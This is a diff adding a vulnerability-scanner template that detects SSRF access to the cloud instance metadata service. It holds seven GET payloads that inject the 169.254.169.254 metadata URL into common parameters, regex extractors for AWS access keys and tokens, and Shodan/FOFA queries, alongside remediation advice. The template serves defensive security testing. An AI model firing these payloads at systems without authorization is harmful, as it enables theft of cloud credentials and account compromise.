@@ -1,0 +1,88 @@
+id: wanaware-web-cloud-metadata-ssrf
+
+info:
+  name: Cloud Metadata SSRF — Instance Metadata Service Accessible
+  author: wanaware
+  severity: critical
+  description: |
+    The application is vulnerable to Server-Side Request Forgery (SSRF) that reaches
+    the cloud provider's Instance Metadata Service (IMDS). An attacker can inject
+    the internal metadata endpoint (169.254.169.254 for AWS/GCP/Azure) via URL
+    parameters and receive cloud credentials, IAM role names, instance identifiers,
+    and other sensitive infrastructure data. In AWS environments this can lead to
+    full account compromise via credential theft from the metadata endpoint.
+  reference:
+    - https://owasp.org/www-community/attacks/Server_Side_Request_Forgery
+    - https://docs.aws.amazon.com/AWSEC2/latest/UserGuide/instance-metadata-security.html
+  tags: ssrf,cloud,aws,gcp,azure,metadata,critical
+  classification:
+    cwe-id: CWE-918
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:N
+    cvss-score: 9.8
+    epss-score: 0.87
+  metadata:
+    verified: true
+    max-request: 7
+    shodan-query: 'http.html:"ami-id"'
+    fofa-query: 'body="ami-id" || body="instance-id"'
+    remediation: |
+      1. Implement a server-side allowlist for outbound HTTP requests — block
+         RFC-1918 addresses (10.x, 172.16-31.x, 192.168.x) and 169.254.x.x.
+      2. Upgrade to IMDSv2 on AWS (requires PUT token request, defeats basic SSRF).
+      3. Validate and sanitize all URL inputs before making server-side requests.
+      4. Use a dedicated egress proxy with an explicit allowlist of permitted hosts.
+      5. Apply network-level controls (security groups, firewall) to block IMDS
+         access from application subnets if the app does not need instance metadata.
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/?url=http://169.254.169.254/latest/meta-data/"
+      - "{{BaseURL}}/?redirect=http://169.254.169.254/latest/meta-data/"
+      - "{{BaseURL}}/?path=http://169.254.169.254/latest/meta-data/"
+      - "{{BaseURL}}/?src=http://169.254.169.254/latest/meta-data/"
+      - "{{BaseURL}}/?href=http://169.254.169.254/latest/meta-data/"
+      - "{{BaseURL}}/?uri=http://169.254.169.254/latest/meta-data/"
+      - "{{BaseURL}}/?dest=http://169.254.169.254/latest/meta-data/"
+
+    matchers-condition: or
+    matchers:
+      # AWS metadata signals
+      - type: word
+        words:
+          - "ami-id"
+          - "instance-id"
+          - "instance-type"
+          - "local-ipv4"
+          - "iam/security-credentials"
+        condition: or
+        part: body
+
+      # GCP metadata signals
+      - type: word
+        words:
+          - "computeMetadata"
+          - "instance/service-accounts"
+          - "project/project-id"
+        condition: or
+        part: body
+
+      # Azure metadata signals
+      - type: word
+        words:
+          - "azure.com/metadata"
+          - "MSI_ENDPOINT"
+          - "IDENTITY_ENDPOINT"
+        condition: or
+        part: body
+
+    extractors:
+      - type: regex
+        regex:
+          - '(ami-[a-z0-9]+)'
+          - '(i-[a-f0-9]{8,17})'
+          - '"AccessKeyId"\s*:\s*"([^"]+)"'
+          - '"Token"\s*:\s*"([^"]{20,})"'
+        group: 1
+        name: metadata-evidence
+        part: body
